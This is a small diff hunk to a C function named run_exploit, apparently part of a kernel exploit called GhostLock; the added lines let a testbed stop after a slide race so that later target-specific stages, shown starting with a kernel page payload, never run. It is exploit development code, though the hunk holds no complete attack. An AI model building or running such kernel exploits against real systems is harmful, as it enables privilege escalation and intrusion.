@@ -185,6 +185,12 @@ int run_exploit(int argc, char **argv) {
     return 1;
   }
 
+  if (getenv("GHOSTLOCK_SLIDE_ONLY")) {
+    /* testbed: stop after the slide race so the later stages (whose
+     * addresses are target-specific) never run. */
+    pr_success("slide-only done pid=%d sleep\n", getpid());
+    for (;;) sleep(1);
+  }
   pin_to_core(CORE);
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
 
